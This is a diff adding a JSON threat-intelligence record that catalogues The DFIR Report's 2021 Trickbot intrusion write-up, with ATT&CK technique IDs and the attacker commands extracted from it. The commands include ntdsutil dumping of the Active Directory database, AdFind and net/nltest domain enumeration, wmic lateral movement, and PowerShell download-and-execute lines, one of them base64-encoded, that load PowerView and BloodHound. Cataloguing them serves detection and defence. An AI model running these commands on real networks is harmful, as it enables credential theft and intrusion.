@@ -1,0 +1,187 @@
+{
+ "id": "2021-01-11-dfir-report-trickbot-still-alive-and-well",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "Trickbot Still Alive and Well",
+ "url": "https://thedfirreport.com/2021/01/11/trickbot-still-alive-and-well/",
+ "published": "2021-01-11",
+ "summary": "In October of 2020, the group behind the infamous botnet known as Trickbot had a bad few days. The group was under concerted pressure applied by US Cyber Command infiltrating the botnet, and allegedly, providing alternate configuration files to break the bot’s connections to the larger network. At the same time, Microsoft along with other […]",
+ "techniques": [
+  "T1204",
+  "T1550.002",
+  "T1021.002",
+  "T1055",
+  "T1003",
+  "T1087",
+  "T1087.002",
+  "T1069.002",
+  "T1482",
+  "T1018",
+  "T1021",
+  "T1047",
+  "T1059.001",
+  "T1059",
+  "T1043",
+  "T1571",
+  "T1071",
+  "T1041"
+ ],
+ "cves": [],
+ "queries": [
+  {
+   "language": "YARA",
+   "title": "Yara",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "ntdsutil \"ac in ntds\" \"ifm\" \"cr fu C:\\Perflogs\\1\"",
+   "program": "ntdsutil.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "wmic /node:\"hostname\" process call create \"C:\\Perflogs\\12.bat\"",
+   "program": "wmic.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C adfind.exe -gcb -sc",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f \"(objectcategory=group)\" > ad_group.txt",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -subnets -f (objectCategory=subnet)> subnets.txt",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C adfind.exe -sc",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f \"(objectcategory=organizationalUnit)\" > ad_ous.txt",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f \"objectcategory=computer\" > ad_computers.txt",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f \"(objectcategory=person)\" > ad_users.txt",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"domain admins\" /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"enterprise admins\" /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C nltest /dclist:\"DOMAINNAME\"",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C nltest /domain_trusts /all_trusts",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "IEX (New-Object Net.Webclient).DownloadString('http://127.0.0.1:57637/'); Get-NetComputer -ping -operatingsystem *server*",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -nop -exec bypass -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAGMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQAyADcALgAwAC4AMAAuADEAOgAxADMAOAA3ADUALwAnACkAOwAgAEkAbgB2AG8AawBlAC0AQgBsAG8AbwBkAEgAbwB1AG4AZAAgAC0AQwBvAGwAbABlAGMAdABpAG8AbgBNAGUAZABoAG8AZABzACAAYQBsAGw",
+   "program": "powershell.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "IEX (New-Object Net.Webclient).DownloadString('http://127.0.0.1:13875/'); Invoke-BloodHound -CollectionMethods all",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "IEX (New-Object Net.Webclient).DownloadString('http://127.0.0.1:35248/'); Get-NetComputer -operatingsystem *server*",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "IEX (New-Object Net.Webclient).DownloadString('http://127.0.0.1:42680/'); Invoke-UserHunter -username actual_user_name",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "IEX (New-Object Net.Webclient).DownloadString('http://127.0.0.1:24774/'); Get-NetSession -computername actual_computer_name",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "IEX (New-Object Net.Webclient).DownloadString('http://127.0.0.1:20744/'); Get-NetRDPSession -computername actual_computer_name",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /c C:\\Perflogs\\434.bat",
+   "program": "cmd.exe",
+   "section": "Lateral Movement"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "wmic /node:\"192.168.1.2\" process call create \"C:\\Perflogs\\434.bat\"",
+   "program": "wmic.exe",
+   "section": "Lateral Movement"
+  }
+ ]
+}
